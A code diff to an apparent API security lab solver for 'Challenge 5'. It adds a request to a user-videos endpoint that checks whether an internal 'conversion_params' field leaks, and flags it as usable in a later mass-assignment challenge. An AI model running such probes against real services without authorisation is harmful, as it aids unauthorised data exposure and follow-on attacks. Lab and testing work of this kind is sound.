@@ -21,9 +21,20 @@ def get_dashboard(base_url: str, token: str, timeout: float = 15) -> Optional[Di
     headers = {"Authorization": f"Bearer {token}"}
     try:
         return requests.get(f"{base_url.rstrip('/')}/identity/api/v2/user/dashboard",
-                           headers=headers, timeout=timeout).json()
+                            headers=headers, timeout=timeout).json()
     except:
         return None
+
+def get_profile_video(base_url: str, token: str, video_id, timeout: float = 15) -> Optional[Dict[str, Any]]:
+    headers = {"Authorization": f"Bearer {token}"}
+    try:
+        r = requests.get(f"{base_url.rstrip('/')}/identity/api/v2/user/videos/{video_id}",
+                         headers=headers, timeout=timeout)
+        if r.status_code == 200:
+            return r.json()
+    except:
+        pass
+    return None
 
 def main():
     parser = argparse.ArgumentParser(description="Challenge 5: Internal Video Property")
@@ -45,13 +56,18 @@ def main():
     dashboard = get_dashboard(base_url, token)
     if not dashboard or dashboard.get("video_id") is None:
         print("[!] No videos found"); sys.exit(1)
+    video_id = dashboard.get("video_id")
 
     print(f"\n[*] Analyzing video response for internal properties...")
+    video = get_profile_video(base_url, token, video_id)
+    if not video:
+        print("[!] Could not fetch profile video"); sys.exit(1)
+
     print(f"\n[Video 1]")
-    print(f"  ID: {dashboard.get('video_id')}")
-    print(f"  Name: {dashboard.get('video_name')}")
-    if "conversion_params" in dashboard:
-        print(f"  [LEAKED] conversion_params: {dashboard.get('conversion_params')}")
+    print(f"  ID: {video.get('id', video_id)}")
+    print(f"  Name: {video.get('video_name')}")
+    if "conversion_params" in video:
+        print(f"  [LEAKED] conversion_params: {video.get('conversion_params')}")
         print(f"\n[!] VULNERABLE: Internal property 'conversion_params' exposed")
         print(f"[!] Can be exploited in Challenge 10 (Mass Assignment)")
     else:
